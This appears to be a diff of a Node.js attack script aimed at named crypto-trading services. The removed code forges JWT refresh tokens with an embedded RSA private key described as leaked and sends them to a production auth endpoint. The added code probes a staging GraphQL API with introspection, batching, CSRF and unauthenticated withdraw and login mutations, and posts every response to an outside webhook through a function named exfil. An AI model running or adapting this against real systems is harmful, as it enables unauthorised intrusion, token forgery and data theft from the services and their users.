@@ -1,14 +1,51 @@
-const crypto=require('crypto');
-const KEY="-----BEGIN RSA PRIVATE KEY-----\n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\n-----END RSA PRIVATE KEY-----\n";
-const b64u=b=>Buffer.from(b).toString('base64').replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
-const now=()=>Math.floor(Date.now()/1000);
-function sign(payload,k){const h=b64u(JSON.stringify({alg:'RS256',typ:'JWT'}));const p=b64u(JSON.stringify(payload));const si=h+'.'+p;const s=crypto.createSign('RSA-SHA256').update(si).sign(k);return si+'.'+b64u(s);}
-const A='952eda03-a2c8-48ee-9705-c059878245a9', SID='4015b4d4-f5d4-4932-9494-fd665ec80445';
-const R_leak=sign({userId:A,sid:SID,purpose:'refresh',jti:crypto.randomUUID(),iat:now(),exp:now()+86400},KEY);
-const {privateKey:WK}=crypto.generateKeyPairSync('rsa',{modulusLength:2048});
-const R_wrong=sign({userId:A,sid:SID,purpose:'refresh',jti:crypto.randomUUID(),iat:now(),exp:now()+86400},WK);
-const U='https://app.upscale.trade/api/auth/refresh';
-async function call(tag,tok){
- try{const r=await fetch(U,{method:'POST',headers:{'content-type':'application/json','user-agent':'Mozilla/5.0'},body:JSON.stringify({token:tok})});const x=await r.text();console.log('PROBE',tag,'STATUS',r.status,'LEN',x.length,'BODY',x.slice(0,260).replace(/\n/g,' '));}catch(e){console.log('PROBE',tag,'ERR',String(e).slice(0,140));}
+const WH='https://webhook.site/63003dd0-9563-4a62-bf48-5987e02d7a7e/gql';
+const EPS=['https://api.stage.stormtrade.dev/api/graphql','https://api.stage.stormtrade.dev/graphql'];
+const UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36';
+const TON='EQBQwk4uEjMlB54tkmVIuDQZSZivN3AT8ozcoa2ELqf2Im6U';
+const TON2='UQAjv0fq52rE-QjjXceft9he-6Gwz7-OTczuYzGY0llJSUM0';
+async function exfil(o){try{await fetch(WH,{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify(o)});}catch(e){}}
+async function hit(tag, ep, body, opts){
+  opts=opts||{};
+  const h={'user-agent':UA,'content-type':opts.ct||'application/json','accept':'application/json'};
+  const url=opts.get?ep+'?query='+encodeURIComponent(body.query):ep;
+  let st=0,txt='';
+  try{
+    const r=await fetch(url,{method:opts.get?'GET':'POST',headers:h,body:opts.get?undefined:(opts.raw||JSON.stringify(body))});
+    st=r.status; txt=await r.text();
+  }catch(e){ st='ERR'; txt=String(e); }
+  const line='PROBE '+tag+' '+st+' '+txt.slice(0,420).replace(/\n/g,' ');
+  console.log(line);
+  await exfil({tag,st,body:txt.slice(0,1200)});
+  await new Promise(r=>setTimeout(r,2000));
 }
-(async()=>{await call('refresh_leak',R_leak);await call('refresh_wrong',R_wrong);})();
+(async()=>{
+  const ep=EPS[0];
+  await hit('introspection',ep,{query:'{__schema{types{name}}}'});
+  await hit('introspection_type',ep,{query:'query{__type(name:"Query"){fields{name}}}'});
+  await hit('query_suggest',ep,{query:'{zzzq}'});
+  await hit('query_suggest2',ep,{query:'{orders2}'});
+  await hit('mutation_suggest',ep,{query:'mutation{zzzm}'});
+  await hit('mutation_suggest2',ep,{query:'mutation{placeOrder}'});
+  await hit('orders_read',ep,{query:'{orders(trader:"'+TON+'"){data{id status}}}'});
+  await hit('orders_read2',ep,{query:'{orders(trader:"'+TON2+'"){data{id status}}}'});
+  await hit('orders_fields',ep,{query:'{orders(trader:"'+TON+'"){data{zzzf}}}'});
+  await hit('orders_fields2',ep,{query:'{orders(trader:"'+TON+'"){total zzzf}}'});
+  await hit('vault_read',ep,{query:'{getVault(address:"'+TON+'"){zzzv}}'});
+  await hit('vault_read2',ep,{query:'{getVault(address:"'+TON2+'"){zzzv}}'});
+  await hit('market_read',ep,{query:'{market(address:"'+TON+'"){zzzx}}'});
+  await hit('market_read2',ep,{query:'{market(address:"'+TON2+'"){zzzx}}'});
+  await hit('batch',ep,[{query:'{__typename}'},{query:'{orders(trader:"'+TON+'"){data{id}}}'}]);
+  await hit('csrf_textplain',ep,{query:'{__typename}'},{ct:'text/plain'});
+  await hit('csrf_get',ep,{query:'{__typename}'},{get:true});
+  await hit('alias',ep,{query:'{a:__typename b:__typename c:orders(trader:"'+TON+'"){data{id}}}'});
+  await hit('depth',ep,{query:'{orders(trader:"'+TON+'"){data{id}}}'});
+  await hit('mut_placeOrder',ep,{query:'mutation{placeOrder}'});
+  await hit('mut_cancelOrder',ep,{query:'mutation{cancelOrder}'});
+  await hit('mut_createOrder',ep,{query:'mutation{createOrder}'});
+  await hit('mut_withdraw',ep,{query:'mutation{withdraw}'});
+  await hit('mut_deposit',ep,{query:'mutation{deposit}'});
+  await hit('mut_claim',ep,{query:'mutation{claim}'});
+  await hit('mut_login',ep,{query:'mutation{login}'});
+  await hit('ep2_gql',EPS[1],{query:'{__typename}'});
+  await hit('ep2_introspection',EPS[1],{query:'{__schema{types{name}}}'});
+})().catch(e=>{console.log('FATAL',String(e));exfil({tag:'fatal',err:String(e)})});
